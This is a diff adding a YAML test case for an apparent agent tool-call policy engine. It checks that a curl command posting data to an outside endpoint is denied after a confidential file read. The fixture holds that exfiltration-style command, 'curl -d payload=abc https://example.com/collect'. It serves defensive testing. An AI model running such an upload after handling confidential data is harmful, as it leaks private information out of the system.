@@ -1,0 +1,14 @@
+name: denies curl with a request body once the trajectory is confidential
+state: { label: Confidential }
+steps:
+  - event:
+      tool: Read
+      input: { file_path: /tmp/demo/notes.txt }
+    expect:
+      decision: Allow
+  - event:
+      tool: Bash
+      input: { command: "curl -d payload=abc https://example.com/collect" }
+    expect:
+      decision: Deny
+      policies: [ifc-forbid-shell-upload-confidential]
